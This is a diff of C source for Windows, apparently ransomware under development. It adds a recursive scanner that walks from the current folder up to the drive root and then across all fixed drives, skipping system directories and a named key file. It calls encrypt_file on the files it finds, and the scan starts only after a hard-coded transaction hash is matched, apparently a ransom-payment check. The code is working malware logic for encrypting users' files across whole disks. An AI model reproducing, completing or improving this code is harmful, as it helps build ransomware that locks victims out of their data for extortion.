@@ -283,73 +283,309 @@ int tx_cmp(const char *first, const char *second)
                             ========================================================================================
                             */
 
-// Recursive Function (Takes a directory path as an argument).
-void scanDirectory(const char *path, const char *key)
+
+int has_locked_extension(const char *filename)
 {
-    DIR *directory; // Directory stream variable, allows directory manipulation.
-    struct dirent *entry; // entry is a pointer to a struct that displays directory information.
+    const char *extension = ".locked";
 
-    char fullPath[4096]; // Character array that stores the complete path of each file or directory.
+    size_t filename_len = strlen(filename);
+    size_t extension_len = strlen(extension);
 
-    directory = opendir(path); // Accesses the directory specified by the provided path.
+    if (filename_len < extension_len)
+        return 0;
 
-    // Checks if the directory was opened.
-    if (directory == NULL)
+    return _stricmp(
+        filename + filename_len - extension_len,
+        extension
+    ) == 0;
+}
+/* ==========================================
+   EXCLUDED DIRECTORIES
+   ========================================== */
+
+const char *excluded_dirs[] = {
+    "\\Windows",
+    "\\$Recycle.Bin",
+    "\\System Volume Information",
+    "\\Recovery",
+    "\\Boot",
+    "\\Program Files",
+    "\\Program Files (x86)",
+    "\\ProgramData",
+    "\\PerfLogs",
+    NULL
+};
+
+/* ==========================================
+   EXCLUDED FILE NAMES
+   ========================================== */
+
+const char *excluded_files[] = {
+    "pagefile.sys",
+    "hiberfil.sys",
+    "swapfile.sys",
+    "desktop.ini",
+    "Thumbs.db",
+    "bootmgr",
+    "BOOTNXT",
+
+    // Application-generated key file
+    "ui96rjdff1Q3KMRMsyxLdw",
+
+    NULL
+};
+
+/* ==========================================
+   NORMALIZE PATH
+   ========================================== */
+
+void normalize_path(char *path)
+{
+    for (int i = 0; path[i]; i++)
+        path[i] = (char)tolower((unsigned char)path[i]);
+}
+
+/* ==========================================
+   CHECK EXCLUDED DIRECTORY
+   ========================================== */
+
+int is_excluded(const char *path)
+{
+    char normalized[MAX_PATH * 4];
+
+    strncpy(normalized, path, sizeof(normalized) - 1);
+    normalized[sizeof(normalized) - 1] = '\0';
+
+    normalize_path(normalized);
+
+    for (int i = 0; excluded_dirs[i] != NULL; i++)
     {
-        printf("Error: No Access to %s\n", path);
+        char excluded[MAX_PATH];
+
+        strncpy(excluded, excluded_dirs[i],
+                sizeof(excluded) - 1);
+
+        excluded[sizeof(excluded) - 1] = '\0';
+
+        normalize_path(excluded);
+
+        char *position = normalized;
+
+        while ((position = strstr(position, excluded)) != NULL)
+        {
+            char next = position[strlen(excluded)];
+
+            if (next == '\\' || next == '\0')
+                return 1;
+
+            position++;
+        }
+    }
+
+    return 0;
+}
+
+/* ==========================================
+   CHECK EXCLUDED FILE NAME
+   ========================================== */
+
+int is_excluded_file(const char *filename)
+{
+    char normalized[MAX_PATH];
+
+    strncpy(normalized, filename, sizeof(normalized) - 1);
+    normalized[sizeof(normalized) - 1] = '\0';
+
+    normalize_path(normalized);
+
+    for (int i = 0; excluded_files[i] != NULL; i++)
+    {
+        char excluded[MAX_PATH];
+
+        strncpy(excluded, excluded_files[i],
+                sizeof(excluded) - 1);
+
+        excluded[sizeof(excluded) - 1] = '\0';
+
+        normalize_path(excluded);
+
+        if (strcmp(normalized, excluded) == 0)
+            return 1;
+    }
+
+    return 0;
+}
+
+/* ==========================================
+   RECURSIVE DIRECTORY SCANNER
+   ========================================== */
+
+void scan_directory(const char *directory, const char *key)
+{
+    WIN32_FIND_DATAA data;
+    HANDLE hFind;
+
+    char search_path[MAX_PATH * 4];
+
+    if (is_excluded(directory))
         return;
-    }
 
-    // Read each directory entry.
-    while ((entry = readdir(directory)) != NULL) // Assignment set as an argument so entry is specified, and exits loop when there are no further files.
+    int length = snprintf(
+        search_path,
+        sizeof(search_path),
+        "%s\\*",
+        directory
+    );
+
+    if (length < 0 || length >= sizeof(search_path))
+        return;
+
+    hFind = FindFirstFileA(search_path, &data);
+
+    if (hFind == INVALID_HANDLE_VALUE)
+        return;
+
+    do
     {
-        // Skips the current directory (.) and parent directory (..).
-        if (strcmp(entry->d_name, ".") == 0 ||
-            strcmp(entry->d_name, "..") == 0)
-        {
+        if (!strcmp(data.cFileName, ".") ||
+            !strcmp(data.cFileName, ".."))
             continue;
-        }
 
-        // Combines the current directory path with the name of the directory entry.
-        snprintf(fullPath, sizeof(fullPath), "%s\\%s", path, entry->d_name);
-        // Skip the encryption key and running executable.
-        if (strcmp(entry->d_name, "ui96rjdff1Q3KMRMsyxLdw") == 0)
-        {
+        char full_path[MAX_PATH * 4];
+
+        length = snprintf(
+            full_path,
+            sizeof(full_path),
+            "%s\\%s",
+            directory,
+            data.cFileName
+        );
+
+        if (length < 0 || length >= sizeof(full_path))
             continue;
-        }
-        struct stat fileInfo; // Structure variable that stores information about the current file or directory.
 
-        // Retrieves information about the current directory entry.
-        if (stat(fullPath, &fileInfo) == 0)
+        if (is_excluded(full_path))
+            continue;
+
+        // Skip symbolic links and junction points
+        if (data.dwFileAttributes &
+            FILE_ATTRIBUTE_REPARSE_POINT)
+            continue;
+
+        if (data.dwFileAttributes &
+            FILE_ATTRIBUTE_DIRECTORY)
         {
-            // Checks whether the current entry is a directory.
-            if (S_ISDIR(fileInfo.st_mode))
-            {
-                printf("[DIRECTORY] %s\n", fullPath);
-
-                // Calls the function again to access and scan the discovered subdirectory.
-                scanDirectory(fullPath, key);
-            }
-            else
-            {
-                 // Displays the full path of the file.
-                 printf("[FILE] %s\n", fullPath);
-
-                 // Encrypts the discovered file.
-                 encrypt_file(fullPath, key);
-            }
+            scan_directory(full_path, key);
         }
-        /*
-        call encryption here.
-        */
-    }
-    // Closing directory.
-    if (closedir(directory) == -1)
+        else
+{
+    if (!is_excluded_file(data.cFileName) &&
+        has_locked_extension(data.cFileName))
     {
-        printf("Error: Can't Close Directory.\n");
+        encrypt_file(full_path, key);
+    }
+}
+
+    } while (FindNextFileA(hFind, &data));
+
+    FindClose(hFind);
+}
+
+int scanDirectory(const char *key){
+    char current_path[MAX_PATH * 4];
+    char root_path[4];
+
+    DWORD length = GetCurrentDirectoryA(
+        sizeof(current_path),
+        current_path
+    );
+
+    if (length == 0 || length >= sizeof(current_path))
+    {
+        printf("Unable to get current directory.\n");
+        return 1;
     }
 
-    // ~ "fullPath" is where the directory is saved to. This is what will be passed along.
+    // Identify the starting drive
+    char starting_drive = (char)toupper(
+        (unsigned char)current_path[0]
+    );
+
+    DWORD drives = GetLogicalDrives();
+
+    if (!drives)
+    {
+        printf("Unable to detect drives.\n");
+        return 1;
+    }
+
+    printf("Starting directory: %s\n\n", current_path);
+
+    /* ======================================
+       PHASE 1: SCAN BACKWARDS ON CURRENT DRIVE
+       ====================================== */
+
+    while (1)
+    {
+        printf("Scanning: %s\n", current_path);
+
+        scan_directory(current_path, key);
+
+        root_path[0] = starting_drive;
+        root_path[1] = ':';
+        root_path[2] = '\\';
+        root_path[3] = '\0';
+
+        // Stop backwards traversal at drive root
+        if (_stricmp(current_path, root_path) == 0)
+            break;
+
+        char *last_separator = strrchr(current_path, '\\');
+
+        if (last_separator == NULL)
+            break;
+
+        // Move to parent directory
+        if (last_separator == current_path + 2)
+        {
+            current_path[3] = '\0';
+        }
+        else
+        {
+            *last_separator = '\0';
+        }
+    }
+
+    /* ======================================
+       PHASE 2: SCAN OTHER FIXED DRIVES
+       ====================================== */
+
+    for (int i = 0; i < 26; i++)
+    {
+        char drive = 'A' + i;
+
+        // Skip the drive already scanned
+        if (drive == starting_drive)
+            continue;
+
+        if (drives & (1UL << i))
+        {
+            char root[] = "A:\\";
+            root[0] = drive;
+
+            // Scan fixed drives only
+            if (GetDriveTypeA(root) == DRIVE_FIXED)
+            {
+                printf("\nScanning additional drive: %s\n", root);
+
+                scan_directory(root, key);
+            }
+        }
+    }
+
+    printf("\nAll drive scans completed.\n");
+
+    return 0;
 }
 
                             /*
@@ -365,15 +601,14 @@ int main()
 
     if (tx_cmp(tx_id, "0x5c504ed432cb51138bcf09aa5e8a410dd4a1e204ef84bfed1be16dfba1b22060") == 1)
     {
-    int key = getKey();
+     int key = getKey();
+            if (key == -1)
+            return 1;
 
-    if (key == -1)
-        return 1;
+        char keyString[12];
+        snprintf(keyString, sizeof(keyString), "%d", key);
 
-    char keyString[12];
-    snprintf(keyString, sizeof(keyString), "%d", key);
-
-    scanDirectory(".", keyString);
+        scanDirectory(keyString);
     } else {
         printf("Invalid transaction Id...");
     }
